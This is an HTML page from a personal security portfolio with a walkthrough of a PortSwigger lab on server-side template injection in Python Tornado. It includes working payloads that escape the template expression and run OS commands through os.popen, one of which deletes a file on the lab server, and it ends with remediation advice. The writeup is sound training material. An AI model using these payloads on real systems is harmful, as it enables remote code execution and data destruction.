@@ -1,0 +1,608 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8"/>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>Lab 36: Basic Server-Side Template Injection (Code Context) — PortSwigger Writeup | Kun Poonkasetvatana</title>
+  <meta name="description" content="Escaping Tornado's {{...}} code context with 7*7}} in blog-post-author-display to execute os.popen and delete /home/carlos/morale.txt." />
+  <meta property="og:type" content="article" />
+  <meta property="og:title" content="Lab 36: Basic Server-Side Template Injection (Code Context) — PortSwigger Writeup" />
+  <meta property="og:description" content="Escaping Tornado's {{...}} code context with 7*7}} in blog-post-author-display to execute os.popen and delete /home/carlos/morale.txt." />
+  <meta name="twitter:card" content="summary" />
+  <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='14' fill='%2316191E'/%3E%3Ctext x='50%25' y='55%25' dominant-baseline='middle' text-anchor='middle' font-family='monospace' font-size='28' font-weight='bold' fill='%234ADE80'%3E%3E_%3C/text%3E%3C/svg%3E" />
+  <!-- Immediate Theme Application (Prevents FOUT) -->
+  <script>
+    (function() {
+      try {
+        var theme = localStorage.getItem('theme');
+        if (theme) {
+          document.documentElement.setAttribute('data-theme', theme);
+        } else if (window.matchMedia && window.matchMedia('(prefers-color-scheme: dark)').matches) {
+          document.documentElement.setAttribute('data-theme', 'dark');
+        }
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="stylesheet" href="../style.css?v=6.5"/>
+  <link rel="preconnect" href="https://fonts.googleapis.com"/>
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin/>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Inter:wght@400;500;600;700;800&family=Sarabun:wght@300;400;500;600&display=swap" rel="stylesheet"/>
+</head>
+<body class="writeup-page">
+
+  <!-- TOP NAVBAR -->
+  <nav class="navbar">
+    <div class="nav-inner">
+      <a href="../index.html" class="nav-logo">
+        <span class="logo-badge">&gt;</span> Kun Poonkasetvatana
+        <span class="logo-handle">(@OfflineDevc)</span>
+      </a>
+      <div class="nav-links">
+        <a href="../index.html" class="nav-link-item">Home</a>
+        <a href="../index.html#writeups" class="nav-link-item">THM</a>
+        <a href="../index.html#portswigger" class="nav-link-item active">PortSwigger</a>
+        <a href="../index.html#about" class="nav-link-item">About</a>
+
+        <!-- Theme Toggle Button -->
+        <button class="theme-toggle-btn" id="themeToggle" type="button" aria-label="Toggle Dark/Light Mode" title="Toggle Dark/Light Mode">
+          <svg class="sun-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <circle cx="12" cy="12" r="5"></circle>
+            <line x1="12" y1="1" x2="12" y2="3"></line>
+            <line x1="12" y1="21" x2="12" y2="23"></line>
+            <line x1="4.22" y1="4.22" x2="5.64" y2="5.64"></line>
+            <line x1="18.36" y1="18.36" x2="19.78" y2="19.78"></line>
+            <line x1="1" y1="12" x2="3" y2="12"></line>
+            <line x1="21" y1="12" x2="23" y2="12"></line>
+            <line x1="4.22" y1="19.78" x2="5.64" y2="18.36"></line>
+            <line x1="18.36" y1="5.64" x2="19.78" y2="4.22"></line>
+          </svg>
+          <svg class="moon-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"></path>
+          </svg>
+        </button>
+
+        <div class="nav-social-pills">
+          <a href="https://tryhackme.com/p/Distowel" target="_blank" rel="noopener" class="pill-social" title="TryHackMe Profile">THM</a>
+          <a href="https://profile.hackthebox.com/profile/01a11ceb-de8c-7382-a00c-8fab28836ef1" target="_blank" rel="noopener" class="pill-social" title="HackTheBox Profile">HTB</a>
+          <a href="https://www.linkedin.com/in/kun-poonkasetvatana-4b6317326/" target="_blank" rel="noopener" class="pill-social" title="LinkedIn Profile">IN</a>
+          <a href="https://github.com/OfflineDevc" target="_blank" rel="noopener" class="pill-social" title="GitHub Profile">GH</a>
+        </div>
+      </div>
+    </div>
+  </nav>
+
+  <!-- WRITEUP HERO HEADER -->
+  <header class="writeup-hero">
+    <div class="writeup-hero-inner">
+      <div class="hero-top-meta">
+        <a href="../index.html#portswigger" class="back-link">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>
+          All PortSwigger Labs
+        </a>
+        <div class="author-hero-pill">
+          <span class="author-live-dot"></span>
+          <span>Author: <strong>Kun Poonkasetvatana</strong> (@OfflineDevc) · Published: 01 Jan 2027</span>
+        </div>
+      </div>
+
+      <div class="hero-main-row">
+        <div class="hero-title-group">
+          <span class="room-platform-badge">PORTSWIGGER WEB SECURITY ACADEMY</span>
+          <h1 class="writeup-title">Lab 36: Basic Server-Side Template Injection (Code Context)</h1>
+          <p class="writeup-room-desc">Escaping Tornado's {{...}} code context with 7*7}} in blog-post-author-display to execute os.popen and delete /home/carlos/morale.txt.</p>
+        </div>
+
+        <div class="writeup-badges">
+          <span class="badge diff-medium">Practitioner</span>
+          <span class="badge badge-os">SSTI, Cache Poisoning & Info Disclosure</span>
+          <span class="badge badge-platform">PortSwigger</span>
+        </div>
+      </div>
+    </div>
+  </header>
+
+  <!-- MOBILE SIDEBAR TOGGLE BAR -->
+  <div class="mobile-sidebar-bar">
+    <button class="mobile-sidebar-toggle" id="sidebarToggle" type="button">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><line x1="3" y1="12" x2="21" y2="12"></line><line x1="3" y1="6" x2="21" y2="6"></line><line x1="3" y1="18" x2="21" y2="18"></line></svg>
+      <span>Browse PortSwigger Labs</span>
+    </button>
+    <span style="font-size: 13px; font-weight: 500; color: var(--text-secondary);">Lab 36 (SSTI, Cache Poisoning & Info Disclosure)</span>
+  </div>
+
+  <!-- BACKDROP OVERLAY FOR MOBILE SIDEBAR -->
+  <div class="sidebar-overlay" id="sidebarOverlay"></div>
+
+  <!-- MAIN THREE-COLUMN LAYOUT -->
+  <div class="writeup-layout">
+    <aside class="writeup-sidebar" id="sidebar">
+  <div class="sidebar-author-box">
+    <div class="sidebar-author-name">Kun Poonkasetvatana</div>
+    <div class="sidebar-author-meta">
+      <span class="author-badge-tag">@OfflineDevc</span>
+      <span class="author-badge-thm">PortSwigger Labs</span>
+    </div>
+  </div>
+  <div class="sidebar-header">
+    <span>PORTSWIGGER LABS</span>
+    <span>40 LABS</span>
+  </div>
+  <nav class="sidebar-menu">
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-easy"></span><span>APPRENTICE</span></div>
+        <span class="badge diff-easy">2 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab01-idor.html" class="sidebar-link" title="Lab 01: Insecure Direct Object References (IDOR)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Insecure Direct Object References (IDOR)</span>
+            <span class="sidebar-os-badge">Lab 01</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab25-cors-trusted-null-origin.html" class="sidebar-link" title="Lab 25: CORS Vulnerability with Trusted Null Origin">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">CORS Vulnerability with Trusted Null Origin</span>
+            <span class="sidebar-os-badge">Lab 25</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-medium"></span><span>PRACTITIONER</span></div>
+        <span class="badge diff-medium">35 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab02-multi-step-access-control.html" class="sidebar-link" title="Lab 02: Multi-Step Process with No Access Control">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Multi-Step Process with No Access Control</span>
+            <span class="sidebar-os-badge">Lab 02</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab03-2fa-broken-logic.html" class="sidebar-link" title="Lab 03: 2FA Broken Logic">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">2FA Broken Logic</span>
+            <span class="sidebar-os-badge">Lab 03</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab04-password-reset-poisoning.html" class="sidebar-link" title="Lab 04: Password Reset Poisoning via Middleware">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Password Reset Poisoning via Middleware</span>
+            <span class="sidebar-os-badge">Lab 04</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab05-insufficient-workflow-validation.html" class="sidebar-link" title="Lab 05: Insufficient Workflow Validation">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Insufficient Workflow Validation</span>
+            <span class="sidebar-os-badge">Lab 05</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab06-infinite-money-logic-flow.html" class="sidebar-link" title="Lab 06: Infinite Money Logic Flaw">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Infinite Money Logic Flaw</span>
+            <span class="sidebar-os-badge">Lab 06</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab07-mass-assignment.html" class="sidebar-link" title="Lab 07: Exploiting a Mass Assignment Vulnerability">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Exploiting a Mass Assignment Vulnerability</span>
+            <span class="sidebar-os-badge">Lab 07</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab08-sspp-query-string.html" class="sidebar-link" title="Lab 08: Server-Side Parameter Pollution in Query String">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Server-Side Parameter Pollution in Query String</span>
+            <span class="sidebar-os-badge">Lab 08</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab09-multi-endpoint-race-conditions.html" class="sidebar-link" title="Lab 09: Multi-Endpoint Race Conditions">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Multi-Endpoint Race Conditions</span>
+            <span class="sidebar-os-badge">Lab 09</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab10-rate-limit-race-conditions.html" class="sidebar-link" title="Lab 10: Bypassing Rate Limits via Race Conditions">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Bypassing Rate Limits via Race Conditions</span>
+            <span class="sidebar-os-badge">Lab 10</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab11-blind-sqli-conditional-errors.html" class="sidebar-link" title="Lab 11: Blind SQL Injection with Conditional Errors">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind SQL Injection with Conditional Errors</span>
+            <span class="sidebar-os-badge">Lab 11</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab12-blind-sqli-oob.html" class="sidebar-link" title="Lab 12: Blind SQL Injection with OOB Exfiltration">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind SQL Injection with OOB Exfiltration</span>
+            <span class="sidebar-os-badge">Lab 12</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab13-nosql-operator-injection.html" class="sidebar-link" title="Lab 13: NoSQL Operator Injection (Unknown Fields)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">NoSQL Operator Injection (Unknown Fields)</span>
+            <span class="sidebar-os-badge">Lab 13</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab14-blind-os-command-injection-oob.html" class="sidebar-link" title="Lab 14: Blind OS Command Injection (OOB Exfiltration)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind OS Command Injection (OOB Exfiltration)</span>
+            <span class="sidebar-os-badge">Lab 14</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab15-polyglot-webshell-upload.html" class="sidebar-link" title="Lab 15: RCE via Polyglot Web Shell Upload">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">RCE via Polyglot Web Shell Upload</span>
+            <span class="sidebar-os-badge">Lab 15</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab17-ssrf-open-redirect.html" class="sidebar-link" title="Lab 17: SSRF with Filter Bypass via Open Redirection">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">SSRF with Filter Bypass via Open Redirection</span>
+            <span class="sidebar-os-badge">Lab 17</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab19-blind-xxe-external-dtd.html" class="sidebar-link" title="Lab 19: Blind XXE via Malicious External DTD">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Blind XXE via Malicious External DTD</span>
+            <span class="sidebar-os-badge">Lab 19</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab20-path-traversal-start-of-path.html" class="sidebar-link" title="Lab 20: Path Traversal (Validation of Start of Path)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Path Traversal (Validation of Start of Path)</span>
+            <span class="sidebar-os-badge">Lab 20</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab22-oauth-open-redirect.html" class="sidebar-link" title="Lab 22: Stealing OAuth Access Tokens via Open Redirect">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Stealing OAuth Access Tokens via Open Redirect</span>
+            <span class="sidebar-os-badge">Lab 22</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab23-xss-bypass-csrf.html" class="sidebar-link" title="Lab 23: Exploiting XSS to Bypass CSRF Defenses">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Exploiting XSS to Bypass CSRF Defenses</span>
+            <span class="sidebar-os-badge">Lab 23</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab24-dom-xss-web-messages-json.html" class="sidebar-link" title="Lab 24: DOM XSS via Web Messages and JSON.parse">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">DOM XSS via Web Messages and JSON.parse</span>
+            <span class="sidebar-os-badge">Lab 24</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab26-server-side-prototype-pollution.html" class="sidebar-link" title="Lab 26: Privilege Escalation via Server-Side Prototype Pollution">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Privilege Escalation via Server-Side Prototype Pollution</span>
+            <span class="sidebar-os-badge">Lab 26</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab27-http-request-smuggling-capture-requests.html" class="sidebar-link" title="Lab 27: HTTP Request Smuggling to Capture User Requests">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">HTTP Request Smuggling to Capture User Requests</span>
+            <span class="sidebar-os-badge">Lab 27</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab28-web-cache-deception-normalization.html" class="sidebar-link" title="Lab 28: Origin Server Normalization for Web Cache Deception">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Origin Server Normalization for Web Cache Deception</span>
+            <span class="sidebar-os-badge">Lab 28</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab29-indirect-prompt-injection.html" class="sidebar-link" title="Lab 29: Indirect Prompt Injection">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Indirect Prompt Injection</span>
+            <span class="sidebar-os-badge">Lab 29</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab30-mcp-session-id-auth.html" class="sidebar-link" title="Lab 30: MCP Session ID Used for Authentication">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">MCP Session ID Used for Authentication</span>
+            <span class="sidebar-os-badge">Lab 30</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab31-graphql-private-fields.html" class="sidebar-link" title="Lab 31: Accidental Exposure of Private GraphQL Fields">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Accidental Exposure of Private GraphQL Fields</span>
+            <span class="sidebar-os-badge">Lab 31</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab32-graphql-brute-force-bypass.html" class="sidebar-link" title="Lab 32: Bypassing GraphQL Brute Force Protections">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Bypassing GraphQL Brute Force Protections</span>
+            <span class="sidebar-os-badge">Lab 32</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab33-cross-site-websocket-hijacking.html" class="sidebar-link" title="Lab 33: Cross-Site WebSocket Hijacking">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Cross-Site WebSocket Hijacking</span>
+            <span class="sidebar-os-badge">Lab 33</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab34-modifying-serialized-data-types.html" class="sidebar-link" title="Lab 34: Modifying Serialized Data Types">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Modifying Serialized Data Types</span>
+            <span class="sidebar-os-badge">Lab 34</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab35-java-deserialization-apache-commons.html" class="sidebar-link" title="Lab 35: Exploiting Java Deserialization with Apache Commons">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Exploiting Java Deserialization with Apache Commons</span>
+            <span class="sidebar-os-badge">Lab 35</span>
+          </a>
+        </li>
+        <li class="sidebar-item active">
+          <a href="portswigger-lab36-ssti-code-context.html" class="sidebar-link" title="Lab 36: Basic Server-Side Template Injection (Code Context)">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Basic Server-Side Template Injection (Code Context)</span>
+            <span class="sidebar-os-badge">Lab 36</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab37-ssti-information-disclosure-objects.html" class="sidebar-link" title="Lab 37: SSTI with Information Disclosure via User-Supplied Objects">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">SSTI with Information Disclosure via User-Supplied Objects</span>
+            <span class="sidebar-os-badge">Lab 37</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab38-web-cache-poisoning-unkeyed-header.html" class="sidebar-link" title="Lab 38: Web Cache Poisoning with an Unkeyed Header">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Web Cache Poisoning with an Unkeyed Header</span>
+            <span class="sidebar-os-badge">Lab 38</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab39-parameter-cloaking.html" class="sidebar-link" title="Lab 39: Parameter Cloaking">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Parameter Cloaking</span>
+            <span class="sidebar-os-badge">Lab 39</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab40-info-disclosure-version-control.html" class="sidebar-link" title="Lab 40: Information Disclosure in Version Control History">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Information Disclosure in Version Control History</span>
+            <span class="sidebar-os-badge">Lab 40</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+    <div class="sidebar-group">
+      <div class="sidebar-group-header">
+        <div class="group-left"><span class="diff-indicator dot-hard"></span><span>EXPERT</span></div>
+        <span class="badge diff-hard">3 LABS</span>
+      </div>
+      <ul class="sidebar-list">
+        <li class="sidebar-item">
+          <a href="portswigger-lab16-webshell-race-condition.html" class="sidebar-link" title="Lab 16: Web Shell Upload via Race Condition">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">Web Shell Upload via Race Condition</span>
+            <span class="sidebar-os-badge">Lab 16</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab18-ssrf-whitelist-filter.html" class="sidebar-link" title="Lab 18: SSRF with Whitelist-Based Input Filter">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">SSRF with Whitelist-Based Input Filter</span>
+            <span class="sidebar-os-badge">Lab 18</span>
+          </a>
+        </li>
+        <li class="sidebar-item">
+          <a href="portswigger-lab21-jwt-algorithm-confusion.html" class="sidebar-link" title="Lab 21: JWT Authentication Bypass via Algorithm Confusion">
+            <span class="sidebar-item-bullet"></span>
+            <span class="sidebar-item-title">JWT Authentication Bypass via Algorithm Confusion</span>
+            <span class="sidebar-os-badge">Lab 21</span>
+          </a>
+        </li>
+      </ul>
+    </div>
+  </nav>
+  <div style="margin-top: 24px; padding-top: 14px; border-top: 1px solid var(--border-light);">
+    <a href="../index.html#portswigger" class="back-link">
+      <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="M19 12H5M12 19l-7-7 7-7"/></svg>
+      <span>Back to Portfolio Grid</span>
+    </a>
+  </div>
+</aside>
+
+    <main class="writeup-main">
+      <article class="writeup-content">
+<h2 id="1-executive-summary-amp-lab-overview">1. Executive Summary &amp; Lab Overview</h2>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Metric</th>
+<th style="text-align: left;">Details</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><strong>Lab Title</strong></td>
+<td style="text-align: left;">Basic Server-Side Template Injection (Code Context)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Platform</strong></td>
+<td style="text-align: left;">PortSwigger Web Security Academy</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Vulnerability Category</strong></td>
+<td style="text-align: left;">Server-Side Template Injection / Remote Code Execution (OWASP A03:2021)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>CWE</strong></td>
+<td style="text-align: left;">CWE-1336 / CWE-94 (Improper Neutralization of Special Elements Used in a Template Engine / Code Injection)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Difficulty</strong></td>
+<td style="text-align: left;">Practitioner</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Target Endpoint</strong></td>
+<td style="text-align: left;"><code>POST /my-account/change-blog-post-author-display</code> (<code>blog-post-author-display</code> parameter)</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Root Cause</strong></td>
+<td style="text-align: left;">User-controlled <code>blog-post-author-display</code> value is concatenated directly inside a Python <strong>Tornado</strong> template expression, allowing an attacker to close the expression with <code>}}</code> and inject arbitrary Python code</td>
+</tr>
+<tr>
+<td style="text-align: left;"><strong>Primary Tools</strong></td>
+<td style="text-align: left;">Burp Suite (Proxy, Repeater)</td>
+</tr>
+</tbody>
+</table>
+<p><img alt="Evidence 1 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020261223201926.png" /></p>
+<h3 id="attack-chain-summary">Attack Chain Summary</h3>
+<ol>
+<li><strong>Account Access &amp; Parameter Discovery</strong>: Authenticated as <code>wiener:peter</code>, inspected the <strong>Preferred name</strong> setting on <code>/my-account</code>, and captured <code>POST /my-account/change-blog-post-author-display</code> (<code>blog-post-author-display=user.nickname</code>).</li>
+<li><strong>SSTI Detection in Comments</strong>: Observed that the preferred name renders in blog post comments; submitting <code>&lt;tag&gt;</code> triggered an <strong>Internal Server Error</strong> and <code>{{7*7}}</code> confirmed server-side template evaluation.</li>
+<li><strong>Engine Identification &amp; Context Escape</strong>: Identified the template engine as <strong>Python Tornado</strong> from error output and escaped the enclosing <code>{{...}}</code> expression context by prefixing <code>7*7}}</code>.</li>
+<li><strong>Remote Code Execution</strong>: Injected <code>{% import os %}{{ os.popen("whoami").read() }}</code> after <code>7*7}}</code> to verify RCE, then executed <code>rm /home/carlos/morale.txt</code> to remove the target file.</li>
+</ol>
+<hr />
+<h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
+<p><strong>Server-Side Template Injection (SSTI)</strong> in a <strong>code context</strong> occurs when user input is inserted directly <em>inside</em> a template expression (for example, <code>{{ &lt;USER_INPUT&gt; }}</code>) rather than outside in plain HTML. Because the input is already evaluated as code, HTML tags or standard XSS probes often trigger syntax errors; however, closing the enclosing expression (<code>}}</code>) allows an attacker to break out and inject arbitrary template directives (<code>{% import os %}</code>) and Python expressions (<code>{{ os.popen(...).read() }}</code>) in engines such as <strong>Tornado</strong>.</p>
+<hr />
+<h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
+<h3 id="31-accessing-the-application-amp-discovering-blog-post-author-display">3.1 Accessing the Application &amp; Discovering <code>blog-post-author-display</code></h3>
+<p>We began by accessing the target web application in the browser.</p>
+<p><img alt="Evidence 2 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101003853.png" /></p>
+<p>We logged in with <code>wiener:peter</code> and noticed the <strong>Preferred name</strong> configuration option on <code>/my-account</code>.</p>
+<p><img alt="Evidence 3 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101003931.png" /></p>
+<p>Updating the preferred name and inspecting the HTTP request revealed <code>POST /my-account/change-blog-post-author-display</code> with the parameter <code>blog-post-author-display=user.nickname</code>.</p>
+<p><img alt="Evidence 4 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101004013.png" /></p>
+<h3 id="32-detecting-ssti-via-blog-comments">3.2 Detecting SSTI via Blog Comments</h3>
+<p>Initially testing <code>&lt;tag&gt;</code> in the preferred name showed no reflection on <code>/my-account</code>, so we checked a blog post's <strong>Comments</strong> section where the author's display name is rendered.</p>
+<p><img alt="Evidence 5 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101000627.png" /></p>
+<p>Submitting <code>&lt;tag&gt;</code> and viewing the comment triggered an <strong>Internal Server Error</strong>, indicating server-side template parsing rather than plain HTML output.</p>
+<p><img alt="Evidence 6 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101000832.png" /></p>
+<p>To confirm SSTI, we set <code>blog-post-author-display={{7*7}}</code>, which evaluated the arithmetic expression server-side when the comment rendered.</p>
+<p><img alt="Evidence 7 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101000931.png" /></p>
+<h3 id="33-escaping-the-tornado-expression-context-amp-achieving-rce">3.3 Escaping the Tornado Expression Context &amp; Achieving RCE</h3>
+<p>Testing an unescaped Tornado RCE payload (<code>{%importos%}{{os.popen("whoami").read()}}</code>) produced an error revealing that the input was already placed inside double curly braces (<code>{{someExpression}}</code>) in <strong>Tornado</strong>:</p>
+<pre><code class="language-http">POST /my-account/change-blog-post-author-display HTTP/2
+Host: &lt;TARGET_HOST&gt;
+Cookie: session=&lt;SESSION_TOKEN&gt;
+Content-Type: application/x-www-form-urlencoded
+
+blog-post-author-display={%importos%}{{os.popen(&quot;whoami&quot;).read()}}&amp;csrf=&lt;CSRF_TOKEN&gt;
+</code></pre>
+<p><img alt="Evidence 8 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101002617.png" /></p>
+<p>We escaped the enclosing <code>{{...}}</code> expression by prefixing <code>7*7}}</code> before the Tornado import and command-execution expression:</p>
+<pre><code class="language-text">blog-post-author-display=7*7}}{%25+import+os+%25}{{+os.popen(&quot;whoami&quot;).read()+}}
+</code></pre>
+<p>Viewing the comment confirmed successful <strong>Remote Code Execution</strong> with the output of <code>whoami</code>.</p>
+<p><img alt="Evidence 9 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101002951.png" /></p>
+<p>Finally, we replaced <code>whoami</code> with <code>rm /home/carlos/morale.txt</code> to delete the target file:</p>
+<pre><code class="language-text">blog-post-author-display=7*7}}{%25+import+os+%25}{{+os.popen(&quot;rm+/home/carlos/morale.txt&quot;).read()+}}
+</code></pre>
+<p><img alt="Evidence 10 — Lab 36: Basic Server-Side Template Injection (Code Context)" src="../images/Pasted%20image%2020270101003113.png" /></p>
+<hr />
+<h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
+<ul>
+<li><strong>Remote Code Execution (RCE)</strong>: Any authenticated user able to modify their display preference can execute arbitrary OS commands on the application server.</li>
+<li><strong>Full Infrastructure Compromise</strong>: Attackers can read secrets, exfiltrate databases, and pivot into internal services.</li>
+</ul>
+<hr />
+<h2 id="5-remediation-amp-security-controls">5. Remediation &amp; Security Controls</h2>
+<ol>
+<li><strong>Avoid Dynamic Template Construction</strong>: Never concatenate user input into template strings or template expressions; pass user preferences as data/enum keys mapped to safe fixed attributes.</li>
+<li><strong>Enforce Strict Allowlisting</strong>: Validate <code>blog-post-author-display</code> against an explicit server-side allowlist (e.g., <code>user.name</code>, <code>user.nickname</code>, <code>user.username</code>).</li>
+<li><strong>Run Templates in Sandboxed Contexts</strong>: Restrict template engines from importing modules (<code>os</code>, <code>subprocess</code>) or accessing arbitrary Python builtins.</li>
+</ol>
+<hr />
+<h2 id="6-tools-used">6. Tools Used</h2>
+<ul>
